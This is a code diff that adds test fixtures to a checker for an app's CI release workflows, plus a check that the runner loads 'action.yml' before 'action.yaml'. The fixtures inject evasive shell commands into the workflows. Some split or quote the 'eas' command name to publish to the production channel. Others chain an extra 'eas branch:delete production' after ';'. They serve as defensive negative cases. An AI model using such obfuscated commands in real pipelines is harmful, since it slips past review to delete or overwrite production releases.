+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        'eas update --branch',
+        '"e"as update --branch',
+      );
+    },
+  },
+  {
+    name: 'a channel publish split inside its command name',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client publishes an update outside preview\/<branch> and release-publishing/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        '    runs-on: ubuntu-latest\n    steps:\n      - run: |\n          ea\\\n          s update --channel production --non-interactive\n',
+      );
+    },
+  },
+  {
+    name: 'a delete with a quoted command name',
+    rule: 'release namespace',
+    message:
+      /development-build\.yml job build-development-client deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        'development-build.yml',
+        '    runs-on: ubuntu-latest\n    steps:\n',
+        "    runs-on: ubuntu-latest\n    steps:\n      - run: e'a's branch:delete production --non-interactive\n",
+      );
+    },
+  },
+  {
+    name: 'cleanup chaining a delete before its own',
+    rule: 'release namespace',
+    message: /deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        CLEANUP_WORKFLOW,
+        'run: eas branch:delete "$BRANCH"',
+        'run: eas branch:delete production; eas branch:delete "$BRANCH"',
+      );
+    },
+  },
+  {
+    name: 'cleanup chaining a delete after its own',
+    rule: 'release namespace',
+    message: /deletes an update branch outside preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        CLEANUP_WORKFLOW,
+        '"$BRANCH" --non-interactive',
+        '"$BRANCH" --non-interactive; eas branch:delete production',
+      );
+    },
+  },
+  {
+    name: 'a preview publish with a quoted subcommand',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        'eas update --branch',
+        "eas 'update' --branch",
+      );
+    },
+  },
+  {
+    name: 'a preview publish whose quote runs onto the next line',
+    rule: 'release namespace',
+    message: /every preview-update\.yml publish should target only preview\/<branch>/u,
+    mutate(workflows) {
+      replaceInWorkflow(
+        workflows,
+        PREVIEW_WORKFLOW,
+        '"${MESSAGE:-$GITHUB_SHA}" \\',
+        '"${MESSAGE:-$GITHUB_SHA}\n          " --channel production \\',
+      );
+    },
+  },
+  {
     name: 'restore without a verified standard APK',
     rule: 'asset safety',
     message: /restore SMS only after/u,
@@ -4627,7 +6413,7 @@ const FIXTURES = [
 ];
 
 /** The minimum number of fixture cases; guards against a vacuous table. */
-const MIN_FIXTURES = 115;
+const MIN_FIXTURES = 217;
 
 /**
  * Proves the fixture harness can observe a broken rule and that the symlinked
@@ -4673,6 +6459,8 @@ export function runFixtures() {
     console.log(`  - ${fixture.name} [${fixture.rule}]`);
   }
 
+  checkManifestPrecedence();
+
   const real = fileURLToPath(import.meta.url);
   const dir = mkdtempSync(join(tmpdir(), 'check-release-symlink-'));
   try {
@@ -4697,8 +6485,30 @@ export function runFixtures() {
   }
 
   console.log(
-    `check-release fixtures: ${FIXTURES.length} rule case(s) and the symlink guard passed.`,
+    `check-release fixtures: ${FIXTURES.length} rule case(s), the manifest order and the symlink guard passed.`,
   );
+}
+
+/**
+ * Asserts that an action with both manifests loads the one the runner runs.
+ * The runner reads `action.yml` whenever it exists, so a check that judged
+ * `action.yaml` instead could pass a cache-safe copy while jobs run the other.
+ *
+ * @returns {void}
+ */
+function checkManifestPrecedence() {
+  const root = mkdtempSync(join(tmpdir(), 'check-release-manifest-'));
+  try {
+    const dir = join(root, ACTIONS, 'both');
+    mkdirSync(dir, { recursive: true });
+    writeFileSync(join(dir, 'action.yml'), 'runs:\n  using: composite\n  steps: []\n');
+    writeFileSync(join(dir, 'action.yaml'), 'runs:\n  using: node24\n  main: index.js\n');
+    if (loadActions(root).get('both')?.runs?.using !== 'composite') {
+      throw new Error('an action with both manifests must load action.yml, as the runner does');
+    }
+  } finally {
+    rmSync(root, { recursive: true, force: true });
+  }
 }
 
 /**
@@ -4727,10 +6537,10 @@ function main() {
   runFixtures();
   if (observed.length === 0) {
     console.log(
-      'Release workflows agree with the app: asset names, update channels, tag\n' +
-        'provenance, gh tokens, pull-request isolation, orchestration, asset safety,\n' +
-        'paginated update lookup, local build hygiene, APK signature profiles,\n' +
-        'release-secret boundaries and secret delivery all hold.',
+      'Release workflows agree with the app: asset names, update channels, the\n' +
+        'preview namespace, tag provenance, gh tokens, pull-request isolation,\n' +
+        'orchestration, asset safety, paginated update lookup, local build hygiene,\n' +
+        'APK signature profiles, release-secret boundaries and secret delivery all hold.',
     );
   }
 }
